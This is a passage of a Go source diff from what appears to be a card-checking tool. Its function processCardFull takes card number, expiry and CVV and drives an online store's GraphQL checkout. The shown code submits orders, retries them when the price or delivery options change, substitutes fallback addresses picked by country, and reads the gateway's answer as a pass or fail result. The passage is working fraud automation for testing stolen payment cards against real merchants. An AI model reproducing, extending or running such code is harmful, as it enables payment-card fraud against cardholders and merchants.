-						if fsr := navMap(fsj, "data", "submitForCompletion"); fsr != nil {
-							ft := fmt.Sprintf("%v", fsr["__typename"])
-							if ft == "SubmitSuccess" || ft == "SubmitAlreadyAccepted" || ft == "SubmittedForCompletion" || ft == "SubmitSuccessWithReceipt" {
-								return evalRetrySubmit(fsr, client, gqlURL, gqlHeaders, sst, gateway, totalPrice, currency)
-							} else if ft == "SubmitFailed" {
-								return CheckResult{false, extractCleanResponse(fmt.Sprintf("%v", fsr["reason"])), gateway, totalPrice, currency}
-							} else if ft == "SubmitRejected" {
-								ferrs := navSlice(fsr, "errors")
-								if len(ferrs) > 0 {
-									if fem, ok := ferrs[0].(map[string]interface{}); ok {
-										fc := fmt.Sprintf("%v", fem["code"])
-										flm := fmt.Sprintf("%v", fem["localizedMessage"])
-										if fc != "" && fc != "<nil>" {
-											return CheckResult{false, sanitizeMsg(extractCleanResponse(fc)), gateway, totalPrice, currency}
+				dsd := map[string]interface{}{"id": opIDSubmitForCompletion, "variables": dsv, "operationName": "SubmitForCompletion"}
+				_, dst, _ := doGQLRequest(client, gqlURL, map[string]string{"operationName": "SubmitForCompletion"}, gqlHeaders, dsd)
+				if dst != "" {
+					var dj2 map[string]interface{}
+					if json.Unmarshal([]byte(dst), &dj2) == nil {
+						if sr := navMap(dj2, "data", "submitForCompletion"); sr != nil {
+							t2 := fmt.Sprintf("%v", sr["__typename"])
+							if t2 == "SubmitSuccess" || t2 == "SubmitAlreadyAccepted" || t2 == "SubmittedForCompletion" || t2 == "SubmitSuccessWithReceipt" {
+								return evalRetrySubmit(sr, client, gqlURL, gqlHeaders, sst, gateway, totalPrice, currency)
+							} else if t2 == "SubmitFailed" {
+								return CheckResult{false, extractCleanResponse(fmt.Sprintf("%v", sr["reason"])), gateway, totalPrice, currency}
+							} else if t2 == "SubmitRejected" {
+								errs2 := navSlice(sr, "errors")
+								if len(errs2) > 0 {
+									if em2, ok := errs2[0].(map[string]interface{}); ok {
+										c2 := fmt.Sprintf("%v", em2["code"])
+										lm2 := fmt.Sprintf("%v", em2["localizedMessage"])
+										if c2 != "" && c2 != "<nil>" {
+											return CheckResult{false, extractCleanResponse(c2), gateway, totalPrice, currency}
 										}
-										return CheckResult{false, sanitizeMsg(extractCleanResponse(flm)), gateway, totalPrice, currency}
+										return CheckResult{false, extractCleanResponse(lm2), gateway, totalPrice, currency}
 									}
 								}
 							}
@@ -2707,261 +2593,407 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
 				return CheckResult{false, "DELIVERY_OPTIONS_CHANGED", gateway, totalPrice, currency}
 			}
 
-			isPriceMismatch := code == "MERCHANDISE_EXPECTED_PRICE_MISMATCH" ||
-				code == "ORDER_TOTAL_CHANGED" ||
-				strings.Contains(combinedLower, "order total has changed")
-
-			if isPriceMismatch {
-				newTotal := ""
-				if sp := navMap(submitResult, "sellerProposal"); sp != nil {
-					for _, k := range []string{"runningTotal", "totalAmount", "total"} {
-						if v := navMap(sp, k, "value"); v != nil {
-							if a := fmt.Sprintf("%v", v["amount"]); a != "" && a != "<nil>" {
-								newTotal = a
-								break
-							}
-						}
-					}
-				}
-				if newTotal == "" {
-					if m := regexp.MustCompile(`"(?:runningTotal|totalAmount)"[^}]{0,200}?"amount"\s*:\s*"([0-9]+\.[0-9]+)"`).FindStringSubmatch(submitText); len(m) > 1 {
-						newTotal = m[1]
-					}
-				}
-
-				psvCopy := deepCopyMap(submitVars)
-				psd := map[string]interface{}{"id": opIDSubmitForCompletion, "variables": psvCopy, "operationName": "SubmitForCompletion"}
-				_, pst, _ := doGQLRequest(client, gqlURL, map[string]string{"operationName": "SubmitForCompletion"}, gqlHeaders, psd)
-				if pst != "" {
-					var psj map[string]interface{}
-					if json.Unmarshal([]byte(pst), &psj) == nil {
-						if psr := navMap(psj, "data", "submitForCompletion"); psr != nil {
-							pt2 := fmt.Sprintf("%v", psr["__typename"])
-							if pt2 == "SubmitSuccess" || pt2 == "SubmitAlreadyAccepted" || pt2 == "SubmittedForCompletion" || pt2 == "SubmitSuccessWithReceipt" {
-								if newTotal != "" {
-									totalPrice = newTotal
-								}
-								return evalRetrySubmit(psr, client, gqlURL, gqlHeaders, sst, gateway, totalPrice, currency)
-							} else if pt2 == "SubmitFailed" {
-								return CheckResult{false, extractCleanResponse(fmt.Sprintf("%v", psr["reason"])), gateway, totalPrice, currency}
-							} else if pt2 == "SubmitRejected" {
-								perrs := navSlice(psr, "errors")
-								if len(perrs) > 0 {
-									if pem, ok := perrs[0].(map[string]interface{}); ok {
-										pc := fmt.Sprintf("%v", pem["code"])
-										plm := fmt.Sprintf("%v", pem["localizedMessage"])
-										if pc != "" && pc != "<nil>" {
-											return CheckResult{false, sanitizeMsg(extractCleanResponse(pc)), gateway, totalPrice, currency}
-										}
-										return CheckResult{false, sanitizeMsg(extractCleanResponse(plm)), gateway, totalPrice, currency}
+			fp1Body := map[string]interface{}{
+				"id": opIDProposal,
+				"variables": map[string]interface{}{
+					"sessionInput": map[string]interface{}{"sessionToken": sst},
+					"queueToken":   queueToken,
+					"discounts":    map[string]interface{}{"lines": []interface{}{}, "acceptUnexpectedDiscounts": true},
+					"delivery": map[string]interface{}{
+						"deliveryLines": []interface{}{map[string]interface{}{
+							"destination": map[string]interface{}{
+								"partialStreetAddress": map[string]interface{}{
+									"address1": addr.Address1, "address2": "", "city": addr.City,
+									"countryCode": addr.CountryCode, "postalCode": addr.PostalCode,
+									"firstName": firstName, "lastName": lastName,
+									"zoneCode": addr.ZoneCode, "phone": addr.Phone,
+								},
+							},
+							"selectedDeliveryStrategy": map[string]interface{}{
+								"deliveryStrategyMatchingConditions": map[string]interface{}{
+									"estimatedTimeInTransit": map[string]interface{}{"any": true},
+									"shipments":              map[string]interface{}{"any": true},
+								},
+								"options": map[string]interface{}{},
+							},
+							"targetMerchandiseLines": map[string]interface{}{"any": true},
+							"deliveryMethodTypes":    []string{"SHIPPING"},
+							"expectedTotalPrice":     map[string]interface{}{"any": true},
+							"destinationChanged":     false,
+						}},
+						"noDeliveryRequired":           []interface{}{},
+						"useProgressiveRates":          false,
+						"prefetchShippingRatesStrategy": nil,
+						"supportsSplitShipping":        true,
+					},
+					"deliveryExpectations":  map[string]interface{}{"deliveryExpectationLines": []interface{}{}},
+					"merchandise":           map[string]interface{}{"merchandiseLines": merchandiseLines},
+					"payment":               map[string]interface{}{"totalAmount": map[string]interface{}{"any": true}, "paymentLines": []interface{}{}, "billingAddress": map[string]interface{}{"streetAddress": map[string]interface{}{"address1": "", "city": "", "countryCode": addr.CountryCode, "lastName": "", "zoneCode": addr.ZoneCode, "phone": ""}}},
+					"buyerIdentity":         proposalVars["buyerIdentity"],
+					"tip":                   map[string]interface{}{"tipLines": []interface{}{}},
+					"taxes":                 proposalVars["taxes"],
+					"note":                  map[string]interface{}{"message": nil, "customAttributes": []interface{}{}},
+					"localizationExtension": map[string]interface{}{"fields": []interface{}{}},
+					"nonNegotiableTerms":    nil,
+					"scriptFingerprint":     proposalVars["scriptFingerprint"],
+					"optionalDuties":        map[string]interface{}{"buyerRefusesDuties": false},
+				},
+				"operationName": "Proposal",
+			}
+			_, fp1Txt, _ := doGQLRequest(client, gqlURL, map[string]string{"operationName": "Proposal"}, gqlHeaders, fp1Body)
+			newStrat := deliveryStrategy
+			newShip := shippingAmount
+			newTax := taxAmount
+			if fp1j := func() map[string]interface{} { var m map[string]interface{}; json.Unmarshal([]byte(fp1Txt), &m); return m }(); fp1j != nil {
+				sp1 := navMap(fp1j, "data", "session", "negotiate", "result", "sellerProposal")
+				if sp1 != nil {
+					if dlLines := navSlice(sp1, "delivery", "deliveryLines"); len(dlLines) > 0 {
+						if dlm := navMap(dlLines[0]); dlm != nil {
+							if avail := navSlice(dlm, "availableDeliveryStrategies"); len(avail) > 0 {
+								if stm := navMap(avail[0]); stm != nil {
+									if h := fmt.Sprintf("%v", stm["handle"]); h != "" && h != "<nil>" {
+										newStrat = h
+									}
+									if amt := navMap(stm, "amount", "value"); amt != nil {
+										newShip = fmt.Sprintf("%v", amt["amount"])
 									}
 								}
 							}
 						}
 					}
+					if taxM := navMap(sp1, "tax", "totalTaxAmount", "value"); taxM != nil {
+						newTax = fmt.Sprintf("%v", taxM["amount"])
+					}
 				}
-				return CheckResult{false, "ORDER_TOTAL_CHANGED", gateway, totalPrice, currency}
 			}
 
-			isDeliveryAddr := code == "DELIVERY_ADDRESS" ||
-				code == "DELIVERY_ADDRESS_INVALID" ||
-				code == "DELIVERY_NO_DELIVERY_STRATEGY_AVAILABLE" ||
-				code == "DELIVERY_NO_DELIVERY_STRATEGY_AVAILABLE_FOR_MERCHANDISE_LINE" ||
-				strings.Contains(combinedLower, "delivery address") ||
-				strings.Contains(combinedLower, "address is invalid") ||
-				strings.Contains(combinedLower, "not deliver to this address") ||
-				strings.Contains(combinedLower, "ship to this address") ||
-				strings.Contains(combinedLower, "no delivery strategy") ||
-				strings.Contains(combinedLower, "no delivery available")
+			vars1 := fp1Body["variables"].(map[string]interface{})
+			dl1 := vars1["delivery"].(map[string]interface{})
+			dlLines1 := dl1["deliveryLines"].([]interface{})
+			dlLine1 := dlLines1[0].(map[string]interface{})
+			dlLine1["selectedDeliveryStrategy"] = map[string]interface{}{
+				"deliveryStrategyByHandle": map[string]interface{}{"handle": newStrat, "customDeliveryRate": false},
+				"options": map[string]interface{}{},
+			}
+			dlLine1["targetMerchandiseLines"] = map[string]interface{}{"lines": []interface{}{map[string]interface{}{"stableId": stableID}}}
+			dlLine1["expectedTotalPrice"] = map[string]interface{}{"value": map[string]interface{}{"amount": newShip, "currencyCode": currency}}
+			dlLine1["destinationChanged"] = false
+			vars1["payment"].(map[string]interface{})["billingAddress"] = map[string]interface{}{
+				"streetAddress": map[string]interface{}{
+					"address1": addr.Address1, "address2": "", "city": addr.City,
+					"countryCode": addr.CountryCode, "postalCode": addr.PostalCode,
+					"firstName": firstName, "lastName": lastName,
+					"zoneCode": addr.ZoneCode, "phone": addr.Phone,
+				},
+			}
+			doGQLRequest(client, gqlURL, map[string]string{"operationName": "Proposal"}, gqlHeaders, fp1Body) //nolint
 
-			if isDeliveryAddr {
-				fbCC := "US"
-				if mapped, ok := deliveryFallbackCC[addr.CountryCode]; ok {
-					fbCC = mapped
+			fsv := deepCopyMap(submitVars)
+			if inp := fsv["input"].(map[string]interface{}); inp != nil {
+				if fDel, ok := inp["delivery"].(map[string]interface{}); ok {
+					if fdLines, ok := fDel["deliveryLines"].([]interface{}); ok && len(fdLines) > 0 {
+						if fdl, ok := fdLines[0].(map[string]interface{}); ok {
+							fdl["selectedDeliveryStrategy"] = map[string]interface{}{
+								"deliveryStrategyByHandle": map[string]interface{}{"handle": newStrat, "customDeliveryRate": false},
+								"options":                  map[string]interface{}{"phone": addr.Phone},
+							}
+							fdl["expectedTotalPrice"] = map[string]interface{}{"value": map[string]interface{}{"amount": newShip, "currencyCode": currency}}
+						}
+					}
 				}
-				fbAddr := pickAddrByCountry(fbCC)
-				fbShipBody := map[string]interface{}{
-					"id": opIDProposal,
-					"variables": map[string]interface{}{
-						"sessionInput": map[string]interface{}{"sessionToken": sst},
-						"queueToken":   queueToken,
-						"discounts":    map[string]interface{}{"lines": []interface{}{}, "acceptUnexpectedDiscounts": true},
-						"delivery": map[string]interface{}{
-							"deliveryLines": []interface{}{map[string]interface{}{
-								"destination": map[string]interface{}{
-									"partialStreetAddress": map[string]interface{}{
-										"address1": fbAddr.Address1, "address2": "", "city": fbAddr.City,
-										"countryCode": fbAddr.CountryCode, "postalCode": fbAddr.PostalCode,
-										"firstName": firstName, "lastName": lastName,
-										"zoneCode": fbAddr.ZoneCode, "phone": fbAddr.Phone,
-									},
-								},
-								"selectedDeliveryStrategy": map[string]interface{}{
-									"deliveryStrategyMatchingConditions": map[string]interface{}{
-										"estimatedTimeInTransit": map[string]interface{}{"any": true},
-										"shipments":              map[string]interface{}{"any": true},
-									},
-									"options": map[string]interface{}{},
-								},
-								"targetMerchandiseLines": map[string]interface{}{"any": true},
-								"deliveryMethodTypes":    []string{"SHIPPING"},
-								"expectedTotalPrice":     map[string]interface{}{"any": true},
-								"destinationChanged":     true,
-							}},
-							"noDeliveryRequired":            []interface{}{},
-							"useProgressiveRates":           false,
-							"prefetchShippingRatesStrategy": nil,
-							"supportsSplitShipping":         true,
-						},
-						"deliveryExpectations":  map[string]interface{}{"deliveryExpectationLines": []interface{}{}},
-						"merchandise":           map[string]interface{}{"merchandiseLines": merchandiseLines},
-						"payment":               map[string]interface{}{"totalAmount": map[string]interface{}{"any": true}, "paymentLines": []interface{}{}, "billingAddress": map[string]interface{}{"streetAddress": map[string]interface{}{"address1": "", "city": "", "countryCode": fbAddr.CountryCode, "lastName": "", "zoneCode": fbAddr.ZoneCode, "phone": ""}}},
-						"buyerIdentity":         proposalVars["buyerIdentity"],
-						"tip":                   map[string]interface{}{"tipLines": []interface{}{}},
-						"taxes":                 proposalVars["taxes"],
-						"note":                  map[string]interface{}{"message": nil, "customAttributes": []interface{}{}},
-						"localizationExtension": map[string]interface{}{"fields": []interface{}{}},
-						"nonNegotiableTerms":    nil,
-						"scriptFingerprint":     proposalVars["scriptFingerprint"],
-						"optionalDuties":        map[string]interface{}{"buyerRefusesDuties": false},
-					},
-					"operationName": "Proposal",
+				if fTax, ok := inp["taxes"].(map[string]interface{}); ok {
+					if pt, ok := fTax["proposedTotalAmount"].(map[string]interface{}); ok {
+						if v, ok := pt["value"].(map[string]interface{}); ok {
+							v["amount"] = newTax
+						}
+					}
 				}
-				_, fbShipTxt, _ := doGQLRequest(client, gqlURL, map[string]string{"operationName": "Proposal"}, gqlHeaders, fbShipBody)
-				fbStrat := deliveryStrategy
-				fbShip := shippingAmount
-				fbTax := taxAmount
-				if fbj := func() map[string]interface{} { var m map[string]interface{}; json.Unmarshal([]byte(fbShipTxt), &m); return m }(); fbj != nil {
-					if sp := navMap(fbj, "data", "session", "negotiate", "result", "sellerProposal"); sp != nil {
-						if dlLines := navSlice(sp, "delivery", "deliveryLines"); len(dlLines) > 0 {
-							if dlm := navMap(dlLines[0]); dlm != nil {
-								if avail := navSlice(dlm, "availableDeliveryStrategies"); len(avail) > 0 {
-									if stm := navMap(avail[0]); stm != nil {
-										if h := fmt.Sprintf("%v", stm["handle"]); h != "" && h != "<nil>" {
-											fbStrat = h
-										}
-										if amt := navMap(stm, "amount", "value"); amt != nil {
-											fbShip = fmt.Sprintf("%v", amt["amount"])
-										}
+			}
+			fsd := map[string]interface{}{"id": opIDSubmitForCompletion, "variables": fsv, "operationName": "SubmitForCompletion"}
+			_, fst, _ := doGQLRequest(client, gqlURL, map[string]string{"operationName": "SubmitForCompletion"}, gqlHeaders, fsd)
+			if fst != "" {
+				var fsj map[string]interface{}
+				if json.Unmarshal([]byte(fst), &fsj) == nil {
+					if fsr := navMap(fsj, "data", "submitForCompletion"); fsr != nil {
+						ft := fmt.Sprintf("%v", fsr["__typename"])
+						if ft == "SubmitSuccess" || ft == "SubmitAlreadyAccepted" || ft == "SubmittedForCompletion" || ft == "SubmitSuccessWithReceipt" {
+							return evalRetrySubmit(fsr, client, gqlURL, gqlHeaders, sst, gateway, totalPrice, currency)
+						} else if ft == "SubmitFailed" {
+							return CheckResult{false, extractCleanResponse(fmt.Sprintf("%v", fsr["reason"])), gateway, totalPrice, currency}
+						} else if ft == "SubmitRejected" {
+							ferrs := navSlice(fsr, "errors")
+							if len(ferrs) > 0 {
+								if fem, ok := ferrs[0].(map[string]interface{}); ok {
+									fc := fmt.Sprintf("%v", fem["code"])
+									flm := fmt.Sprintf("%v", fem["localizedMessage"])
+									if fc != "" && fc != "<nil>" {
+										return CheckResult{false, sanitizeMsg(extractCleanResponse(fc)), gateway, totalPrice, currency}
 									}
+									return CheckResult{false, sanitizeMsg(extractCleanResponse(flm)), gateway, totalPrice, currency}
 								}
 							}
-						}
-						if taxM := navMap(sp, "tax", "totalTaxAmount", "value"); taxM != nil {
-							fbTax = fmt.Sprintf("%v", taxM["amount"])
 						}
 					}
 				}
-				fbDelBody := deepCopyMap(fbShipBody)
-				if fv, ok := fbDelBody["variables"].(map[string]interface{}); ok {
-					if fdel, ok := fv["delivery"].(map[string]interface{}); ok {
-						if fdll, ok := fdel["deliveryLines"].([]interface{}); ok && len(fdll) > 0 {
-							if fdl, ok := fdll[0].(map[string]interface{}); ok {
-								fdl["selectedDeliveryStrategy"] = map[string]interface{}{
-									"deliveryStrategyByHandle": map[string]interface{}{"handle": fbStrat, "customDeliveryRate": false},
-									"options":                  map[string]interface{}{},
+			}
+			return CheckResult{false, "DELIVERY_OPTIONS_CHANGED", gateway, totalPrice, currency}
+		}
+
+		isPriceMismatch := code == "MERCHANDISE_EXPECTED_PRICE_MISMATCH" ||
+			code == "ORDER_TOTAL_CHANGED" ||
+			strings.Contains(combinedLower, "order total has changed")
+
+		if isPriceMismatch {
+			newTotal := ""
+			if sp := navMap(submitResult, "sellerProposal"); sp != nil {
+				for _, k := range []string{"runningTotal", "totalAmount", "total"} {
+					if v := navMap(sp, k, "value"); v != nil {
+						if a := fmt.Sprintf("%v", v["amount"]); a != "" && a != "<nil>" {
+							newTotal = a
+							break
+						}
+					}
+				}
+			}
+			if newTotal == "" {
+				if m := regexp.MustCompile(`"(?:runningTotal|totalAmount)"[^}]{0,200}?"amount"\s*:\s*"([0-9]+\.[0-9]+)"`).FindStringSubmatch(submitText); len(m) > 1 {
+					newTotal = m[1]
+				}
+			}
+
+			psvCopy := deepCopyMap(submitVars)
+			psd := map[string]interface{}{"id": opIDSubmitForCompletion, "variables": psvCopy, "operationName": "SubmitForCompletion"}
+			_, pst, _ := doGQLRequest(client, gqlURL, map[string]string{"operationName": "SubmitForCompletion"}, gqlHeaders, psd)
+			if pst != "" {
+				var psj map[string]interface{}
+				if json.Unmarshal([]byte(pst), &psj) == nil {
+					if psr := navMap(psj, "data", "submitForCompletion"); psr != nil {
+						pt2 := fmt.Sprintf("%v", psr["__typename"])
+						if pt2 == "SubmitSuccess" || pt2 == "SubmitAlreadyAccepted" || pt2 == "SubmittedForCompletion" || pt2 == "SubmitSuccessWithReceipt" {
+							if newTotal != "" {
+								totalPrice = newTotal
+							}
+							return evalRetrySubmit(psr, client, gqlURL, gqlHeaders, sst, gateway, totalPrice, currency)
+						} else if pt2 == "SubmitFailed" {
+							return CheckResult{false, extractCleanResponse(fmt.Sprintf("%v", psr["reason"])), gateway, totalPrice, currency}
+						} else if pt2 == "SubmitRejected" {
+							perrs := navSlice(psr, "errors")
+							if len(perrs) > 0 {
+								if pem, ok := perrs[0].(map[string]interface{}); ok {
+									pc := fmt.Sprintf("%v", pem["code"])
+									plm := fmt.Sprintf("%v", pem["localizedMessage"])
+									if pc != "" && pc != "<nil>" {
+										return CheckResult{false, sanitizeMsg(extractCleanResponse(pc)), gateway, totalPrice, currency}
+									}
+									return CheckResult{false, sanitizeMsg(extractCleanResponse(plm)), gateway, totalPrice, currency}
 								}
-								fdl["targetMerchandiseLines"] = map[string]interface{}{"lines": []interface{}{map[string]interface{}{"stableId": stableID}}}
-								fdl["expectedTotalPrice"] = map[string]interface{}{"value": map[string]interface{}{"amount": fbShip, "currencyCode": currency}}
-								fdl["destinationChanged"] = false
 							}
 						}
 					}
-					if fp, ok := fv["payment"].(map[string]interface{}); ok {
-						fp["billingAddress"] = map[string]interface{}{
-							"streetAddress": map[string]interface{}{
-								"address1": fbAddr.Address1, "address2": "", "city": fbAddr.City,
-								"countryCode": fbAddr.CountryCode, "postalCode": fbAddr.PostalCode,
-								"firstName": firstName, "lastName": lastName,
-								"zoneCode": fbAddr.ZoneCode, "phone": fbAddr.Phone,
+				}
+			}
+			return CheckResult{false, "ORDER_TOTAL_CHANGED", gateway, totalPrice, currency}
+		}
+
+		isDeliveryAddr := code == "DELIVERY_ADDRESS" ||
+			code == "DELIVERY_ADDRESS_INVALID" ||
+			code == "DELIVERY_NO_DELIVERY_STRATEGY_AVAILABLE" ||
+			code == "DELIVERY_NO_DELIVERY_STRATEGY_AVAILABLE_FOR_MERCHANDISE_LINE" ||
+			strings.Contains(combinedLower, "delivery address") ||
+			strings.Contains(combinedLower, "address is invalid") ||
+			strings.Contains(combinedLower, "not deliver to this address") ||
+			strings.Contains(combinedLower, "ship to this address") ||
+			strings.Contains(combinedLower, "no delivery strategy") ||
+			strings.Contains(combinedLower, "no delivery available")
+
+		if isDeliveryAddr {
+			fbCC := "US"
+			if mapped, ok := deliveryFallbackCC[addr.CountryCode]; ok {
+				fbCC = mapped
+			}
+			fbAddr := pickAddrByCountry(fbCC)
+			fbShipBody := map[string]interface{}{
+				"id": opIDProposal,
+				"variables": map[string]interface{}{
+					"sessionInput": map[string]interface{}{"sessionToken": sst},
+					"queueToken":   queueToken,
+					"discounts":    map[string]interface{}{"lines": []interface{}{}, "acceptUnexpectedDiscounts": true},
+					"delivery": map[string]interface{}{
+						"deliveryLines": []interface{}{map[string]interface{}{
+							"destination": map[string]interface{}{
+								"partialStreetAddress": map[string]interface{}{
+									"address1": fbAddr.Address1, "address2": "", "city": fbAddr.City,
+									"countryCode": fbAddr.CountryCode, "postalCode": fbAddr.PostalCode,
+									"firstName": firstName, "lastName": lastName,
+									"zoneCode": fbAddr.ZoneCode, "phone": fbAddr.Phone,
+								},
 							},
-						}
-					}
-					if bi, ok := fv["buyerIdentity"].(map[string]interface{}); ok {
-						if cust, ok := bi["customer"].(map[string]interface{}); ok {
-							cust["countryCode"] = fbAddr.CountryCode
-						}
-						bi["phoneCountryCode"] = fbAddr.CountryCode
-					}
-				}
-				doGQLRequest(client, gqlURL, map[string]string{"operationName": "Proposal"}, gqlHeaders, fbDelBody) //nolint
-				fbsv := deepCopyMap(submitVars)
-				if inp, ok := fbsv["input"].(map[string]interface{}); ok {
-					if fDel, ok := inp["delivery"].(map[string]interface{}); ok {
-						if fdLines, ok := fDel["deliveryLines"].([]interface{}); ok && len(fdLines) > 0 {
-							if fdl, ok := fdLines[0].(map[string]interface{}); ok {
-								fdl["selectedDeliveryStrategy"] = map[string]interface{}{
-									"deliveryStrategyByHandle": map[string]interface{}{"handle": fbStrat, "customDeliveryRate": false},
-									"options":                  map[string]interface{}{"phone": fbAddr.Phone},
-								}
-								fdl["expectedTotalPrice"] = map[string]interface{}{"any": true}
-								if dest, ok := fdl["destination"].(map[string]interface{}); ok {
-									if sa, ok := dest["streetAddress"].(map[string]interface{}); ok {
-										sa["address1"] = fbAddr.Address1
-										sa["city"] = fbAddr.City
-										sa["countryCode"] = fbAddr.CountryCode
-										sa["postalCode"] = fbAddr.PostalCode
-										sa["zoneCode"] = fbAddr.ZoneCode
-										sa["phone"] = fbAddr.Phone
+							"selectedDeliveryStrategy": map[string]interface{}{
+								"deliveryStrategyMatchingConditions": map[string]interface{}{
+									"estimatedTimeInTransit": map[string]interface{}{"any": true},
+									"shipments":              map[string]interface{}{"any": true},
+								},
+								"options": map[string]interface{}{},
+							},
+							"targetMerchandiseLines": map[string]interface{}{"any": true},
+							"deliveryMethodTypes":    []string{"SHIPPING"},
+							"expectedTotalPrice":     map[string]interface{}{"any": true},
+							"destinationChanged":     true,
+						}},
+						"noDeliveryRequired":            []interface{}{},
+						"useProgressiveRates":           false,
+						"prefetchShippingRatesStrategy": nil,
+						"supportsSplitShipping":         true,
+					},
+					"deliveryExpectations":  map[string]interface{}{"deliveryExpectationLines": []interface{}{}},
+					"merchandise":           map[string]interface{}{"merchandiseLines": merchandiseLines},
+					"payment":               map[string]interface{}{"totalAmount": map[string]interface{}{"any": true}, "paymentLines": []interface{}{}, "billingAddress": map[string]interface{}{"streetAddress": map[string]interface{}{"address1": "", "city": "", "countryCode": fbAddr.CountryCode, "lastName": "", "zoneCode": fbAddr.ZoneCode, "phone": ""}}},
+					"buyerIdentity":         proposalVars["buyerIdentity"],
+					"tip":                   map[string]interface{}{"tipLines": []interface{}{}},
+					"taxes":                 proposalVars["taxes"],
+					"note":                  map[string]interface{}{"message": nil, "customAttributes": []interface{}{}},
+					"localizationExtension": map[string]interface{}{"fields": []interface{}{}},
+					"nonNegotiableTerms":    nil,
+					"scriptFingerprint":     proposalVars["scriptFingerprint"],
+					"optionalDuties":        map[string]interface{}{"buyerRefusesDuties": false},
+				},
+				"operationName": "Proposal",
+			}
+			_, fbShipTxt, _ := doGQLRequest(client, gqlURL, map[string]string{"operationName": "Proposal"}, gqlHeaders, fbShipBody)
+			fbStrat := deliveryStrategy
+			fbShip := shippingAmount
+			fbTax := taxAmount
+			if fbj := func() map[string]interface{} { var m map[string]interface{}; json.Unmarshal([]byte(fbShipTxt), &m); return m }(); fbj != nil {
+				if sp := navMap(fbj, "data", "session", "negotiate", "result", "sellerProposal"); sp != nil {
+					if dlLines := navSlice(sp, "delivery", "deliveryLines"); len(dlLines) > 0 {
+						if dlm := navMap(dlLines[0]); dlm != nil {
+							if avail := navSlice(dlm, "availableDeliveryStrategies"); len(avail) > 0 {
+								if stm := navMap(avail[0]); stm != nil {
+									if h := fmt.Sprintf("%v", stm["handle"]); h != "" && h != "<nil>" {
+										fbStrat = h
+									}
+									if amt := navMap(stm, "amount", "value"); amt != nil {
+										fbShip = fmt.Sprintf("%v", amt["amount"])
 									}
 								}
 							}
 						}
 					}
-					if fPay, ok := inp["payment"].(map[string]interface{}); ok {
-						if fPl, ok := fPay["paymentLines"].([]interface{}); ok && len(fPl) > 0 {
-							if fPlm, ok := fPl[0].(map[string]interface{}); ok {
-								if dpm, ok := fPlm["paymentMethod"].(map[string]interface{}); ok {
-									if dcard, ok := dpm["directPaymentMethod"].(map[string]interface{}); ok {
-										dcard["billingAddress"] = map[string]interface{}{
-											"streetAddress": map[string]interface{}{
-												"address1": fbAddr.Address1, "address2": "",
-												"city": fbAddr.City, "countryCode": fbAddr.CountryCode,
-												"postalCode": fbAddr.PostalCode, "firstName": firstName,
-												"lastName": lastName, "zoneCode": fbAddr.ZoneCode, "phone": fbAddr.Phone,
-											},
-										}
+					if taxM := navMap(sp, "tax", "totalTaxAmount", "value"); taxM != nil {
+						fbTax = fmt.Sprintf("%v", taxM["amount"])
+					}
+				}
+			}
+			fbDelBody := deepCopyMap(fbShipBody)
+			if fv, ok := fbDelBody["variables"].(map[string]interface{}); ok {
+				if fdel, ok := fv["delivery"].(map[string]interface{}); ok {
+					if fdll, ok := fdel["deliveryLines"].([]interface{}); ok && len(fdll) > 0 {
+						if fdl, ok := fdll[0].(map[string]interface{}); ok {
+							fdl["selectedDeliveryStrategy"] = map[string]interface{}{
+								"deliveryStrategyByHandle": map[string]interface{}{"handle": fbStrat, "customDeliveryRate": false},
+								"options":                  map[string]interface{}{},
+							}
+							fdl["targetMerchandiseLines"] = map[string]interface{}{"lines": []interface{}{map[string]interface{}{"stableId": stableID}}}
+							fdl["expectedTotalPrice"] = map[string]interface{}{"value": map[string]interface{}{"amount": fbShip, "currencyCode": currency}}
+							fdl["destinationChanged"] = false
+						}
+					}
+				}
+				if fp, ok := fv["payment"].(map[string]interface{}); ok {
+					fp["billingAddress"] = map[string]interface{}{
+						"streetAddress": map[string]interface{}{
+							"address1": fbAddr.Address1, "address2": "", "city": fbAddr.City,
+							"countryCode": fbAddr.CountryCode, "postalCode": fbAddr.PostalCode,
+							"firstName": firstName, "lastName": lastName,
+							"zoneCode": fbAddr.ZoneCode, "phone": fbAddr.Phone,
+						},
+					}
+				}
+				if bi, ok := fv["buyerIdentity"].(map[string]interface{}); ok {
+					if cust, ok := bi["customer"].(map[string]interface{}); ok {
+						cust["countryCode"] = fbAddr.CountryCode
+					}
+					bi["phoneCountryCode"] = fbAddr.CountryCode
+				}
+			}
+			doGQLRequest(client, gqlURL, map[string]string{"operationName": "Proposal"}, gqlHeaders, fbDelBody) //nolint
+			fbsv := deepCopyMap(submitVars)
+			if inp, ok := fbsv["input"].(map[string]interface{}); ok {
+				if fDel, ok := inp["delivery"].(map[string]interface{}); ok {
+					if fdLines, ok := fDel["deliveryLines"].([]interface{}); ok && len(fdLines) > 0 {
+						if fdl, ok := fdLines[0].(map[string]interface{}); ok {
+							fdl["selectedDeliveryStrategy"] = map[string]interface{}{
+								"deliveryStrategyByHandle": map[string]interface{}{"handle": fbStrat, "customDeliveryRate": false},
+								"options":                  map[string]interface{}{"phone": fbAddr.Phone},
+							}
+							fdl["expectedTotalPrice"] = map[string]interface{}{"any": true}
+							if dest, ok := fdl["destination"].(map[string]interface{}); ok {
+								if sa, ok := dest["streetAddress"].(map[string]interface{}); ok {
+									sa["address1"] = fbAddr.Address1
+									sa["city"] = fbAddr.City
+									sa["countryCode"] = fbAddr.CountryCode
+									sa["postalCode"] = fbAddr.PostalCode
+									sa["zoneCode"] = fbAddr.ZoneCode
+									sa["phone"] = fbAddr.Phone
+								}
+							}
+						}
+					}
+				}
+				if fPay, ok := inp["payment"].(map[string]interface{}); ok {
+					if fPl, ok := fPay["paymentLines"].([]interface{}); ok && len(fPl) > 0 {
+						if fPlm, ok := fPl[0].(map[string]interface{}); ok {
+							if dpm, ok := fPlm["paymentMethod"].(map[string]interface{}); ok {
+								if dcard, ok := dpm["directPaymentMethod"].(map[string]interface{}); ok {
+									dcard["billingAddress"] = map[string]interface{}{
+										"streetAddress": map[string]interface{}{
+											"address1": fbAddr.Address1, "address2": "",
+											"city": fbAddr.City, "countryCode": fbAddr.CountryCode,
+											"postalCode": fbAddr.PostalCode, "firstName": firstName,
+											"lastName": lastName, "zoneCode": fbAddr.ZoneCode, "phone": fbAddr.Phone,
+										},
 									}
 								}
 							}
 						}
 					}
-					if fTax, ok := inp["taxes"].(map[string]interface{}); ok {
-						if pt, ok := fTax["proposedTotalAmount"].(map[string]interface{}); ok {
-							if v, ok := pt["value"].(map[string]interface{}); ok {
